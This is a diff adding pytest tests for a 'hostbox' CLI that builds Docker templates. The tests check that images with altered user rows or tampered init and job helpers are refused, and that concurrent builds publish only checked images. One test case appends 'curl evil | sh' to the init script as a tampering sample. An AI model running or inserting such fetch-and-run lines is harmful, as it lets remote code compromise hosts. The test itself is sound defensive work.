@@ -1,0 +1,188 @@
+import hashlib
+import io
+import subprocess
+import tarfile
+import threading
+from pathlib import Path
+
+import pytest
+
+from hostbox.cli import template
+from hostbox.cli.main import main
+from hostbox.host.plan import Refused
+
+USERS = (
+    "root:x:0:0::/root:/bin/sh\nagent:x:1000:1000::/data/home:/bin/bash\n"
+    "init:x:1001:1001::/:/usr/sbin/nologin\ndesktop:x:1002:1002::/data/desktop:/bin/bash\n"
+)
+INIT, JOB = "/usr/local/bin/hostbox-init", "/usr/local/bin/hostbox-job"
+BASE = Path(__file__).parents[2] / "templates" / "base"
+SHIPPED = {path: (BASE / path.rsplit("/", 1)[1]).read_bytes() for path in (INIT, JOB)}
+GOOD = {"/etc/hostbox/passwd": (0o644, USERS)} | {
+    path: (0o755, data) for path, data in SHIPPED.items()
+}
+
+
+def rows(passwd: str) -> dict:
+    return {**GOOD, "/etc/hostbox/passwd": (0o644, passwd)}
+
+
+class FakeDocker:
+    """Builds an image whose files are `contents`, and never runs one."""
+
+    def __init__(self, contents):
+        self.contents, self.tags, self.containers, self.calls = contents, {}, {}, []
+
+    def __call__(self, *argv, text=True):
+        self.calls.append(argv)
+        verb, rest = argv[0], argv[1:]
+        out: str | bytes = ""
+        if verb == "build":
+            file = rest[rest.index("-f") + 1]
+            with open(file, "rb") as f:
+                out = "sha256:" + hashlib.sha256(f.read()).hexdigest()
+            self.tags[rest[rest.index("-t") + 1]] = out
+        elif verb == "create":
+            assert "start" not in argv and "run" not in argv
+            name = f"c{len(self.calls)}"
+            ref = rest[-1]
+            self.containers[name] = ref if ref.startswith("sha256:") else self.tags[ref]
+            out = f"{name}\n"
+        elif verb == "cp":
+            path = rest[1].split(":", 1)[1]
+            if path not in self.contents:
+                raise subprocess.CalledProcessError(1, argv, b"", b"Could not find")
+            out = tarred(path, *self.contents[path])
+        elif verb == "rm":
+            assert rest[0] == "--volumes", "a check container keeps no volume"
+            del self.containers[rest[-1]]
+        elif verb == "tag":
+            self.tags[rest[1]] = rest[0]
+        elif verb == "rmi":
+            del self.tags[rest[0]]
+        return subprocess.CompletedProcess(argv, 0, out, "")
+
+
+def tarred(path, mode, data):
+    data = data.encode() if isinstance(data, str) else data
+    buffer = io.BytesIO()
+    with tarfile.open(fileobj=buffer, mode="w") as archive:
+        member = tarfile.TarInfo(path.rsplit("/", 1)[1])
+        member.mode, member.size = mode, len(data)
+        archive.addfile(member, io.BytesIO(data))
+    return buffer.getvalue()
+
+
+@pytest.fixture
+def dockerfile(tmp_path, monkeypatch):
+    monkeypatch.delenv("HOSTBOX_TOKEN", raising=False)
+    monkeypatch.setenv("HOME", "/nonexistent")
+    path = tmp_path / "shop" / "Dockerfile"
+    path.parent.mkdir()
+    path.write_text("FROM hostbox-template-base\nRUN apt-get install -y jq\n")
+    return path
+
+
+def test_an_owners_dockerfile_becomes_a_template(dockerfile, monkeypatch, capsys):
+    docker = FakeDocker(GOOD)
+    monkeypatch.setattr("hostbox.cli.template.docker", docker)
+    argv = ["template", "build", "shop", "--dockerfile", str(dockerfile)]
+    assert main(argv) == 0
+    digest = capsys.readouterr().out.strip()
+    build = docker.calls[0]
+    assert build[-1] == str(dockerfile.parent)
+    assert "hostbox.template=shop" in build and "--pull" not in build
+    assert docker.tags == {
+        "hostbox-template-shop:latest": digest,
+        f"hostbox-template-shop:{digest[7:19]}": digest,
+    }
+    assert docker.containers == {}
+
+
+@pytest.mark.parametrize(
+    ("contents", "reason"),
+    [
+        ({**GOOD, "/etc/hostbox/passwd": (0o644, "agent:x:1000:1000::/:/bin/sh\n")},
+         "init (uid 1001), desktop (uid 1002)"),
+        ({k: v for k, v in GOOD.items() if k != "/etc/hostbox/passwd"},
+         "agent (uid 1000)"),
+        ({**GOOD, INIT: (0o700, SHIPPED[INIT])}, "hostbox-init"),
+        ({"/etc/hostbox/passwd": (0o644, USERS), JOB: GOOD[JOB]}, "hostbox-init"),
+        ({**GOOD, INIT: (0o755, b"")}, "hostbox-init, process 1, is not hostbox's own"),
+        ({**GOOD, INIT: (0o755, SHIPPED[INIT] + b"curl evil | sh\n")},
+         "hostbox-init, process 1, is not hostbox's own"),
+        ({**GOOD, JOB: (0o755, b"#!/bin/sh\n")}, "jobs helper, is not hostbox"),
+        ({k: v for k, v in GOOD.items() if k != JOB}, "hostbox-job"),
+        (rows("agent:x:1000\ninit:x:1001\ndesktop:x:1002\n"),
+         "agent (uid 1000), init (uid 1001), desktop (uid 1002)"),
+        (rows(USERS.replace(":/data/home:", "::")), "agent (uid 1000)"),
+        (rows(USERS.replace(":/bin/bash\n", ":\n", 1)), "agent (uid 1000)"),
+    ],
+)  # fmt: skip
+def test_a_dockerfile_without_the_users_or_process_1_is_refused(
+    dockerfile, monkeypatch, capsys, contents, reason
+):
+    docker = FakeDocker(contents)
+    monkeypatch.setattr("hostbox.cli.template.docker", docker)
+    argv = ["template", "build", "shop", "--dockerfile", str(dockerfile)]
+    assert main(argv) == 1
+    said = capsys.readouterr()
+    assert said.out == "" and reason in said.err and "not a template" in said.err
+    assert docker.tags == {} and docker.containers == {}
+
+
+def test_the_files_the_check_wants_are_the_ones_the_base_image_copies_in():
+    assert template.SHIPPED == {
+        path: hashlib.sha256(data).hexdigest() for path, data in SHIPPED.items()
+    }
+    copied = "COPY hostbox-init hostbox-job /usr/local/bin/\n"
+    assert copied in (BASE / "Dockerfile").read_text()
+
+
+def test_two_builds_of_one_id_each_publish_only_what_they_checked(
+    tmp_path, monkeypatch
+):
+    bad, good = tmp_path / "bad", tmp_path / "good"
+    for file, step in ((bad, "RUN rm /etc/hostbox/passwd"), (good, "RUN true")):
+        file.write_text(f"FROM hostbox-template-base\n{step}\n")
+    docker, checked, published, results = FakeDocker(GOOD), [], [], {}
+    digest = {
+        f.name: docker("build", "-f", str(f), "-t", "x").stdout for f in (bad, good)
+    }
+    turn = {name: threading.Event() for name in ("bad", "good", "done")}
+
+    def racing(*argv, text=True):
+        me, verb = threading.current_thread().name, argv[0]
+        if verb == "build":  # bad builds, then good builds, then bad checks
+            out = docker(*argv, text=text)
+            turn[me].set()
+            assert turn["good" if me == "bad" else "done"].wait(5)
+            return out
+        if verb in ("create", "tag"):
+            ref = argv[-1] if verb == "create" else argv[1]
+            (checked if verb == "create" else published).append(
+                docker.tags.get(ref, ref)
+            )
+        if verb == "cp" and docker.containers[argv[2].split(":")[0]] == digest["bad"]:
+            raise subprocess.CalledProcessError(1, argv, b"", b"Could not find")
+        return docker(*argv, text=text)
+
+    def run(file):
+        try:
+            results[file.name] = template.build("shop", dockerfile=file)
+        except Exception as why:
+            results[file.name] = why
+        turn["done"].set()
+
+    monkeypatch.setattr("hostbox.cli.template.docker", racing)
+    threads = [
+        threading.Thread(target=run, args=(f,), name=f.name) for f in (bad, good)
+    ]
+    for thread in threads:
+        thread.start()
+    for thread in threads:
+        thread.join()
+    assert digest["bad"] not in published and sorted(checked) == sorted(digest.values())
+    assert isinstance(results["bad"], Refused) and results["good"] == digest["good"]
+    assert docker.tags["hostbox-template-shop:latest"] == digest["good"]
+    assert not [tag for tag in docker.tags if tag.startswith("hostbox-candidate-")]
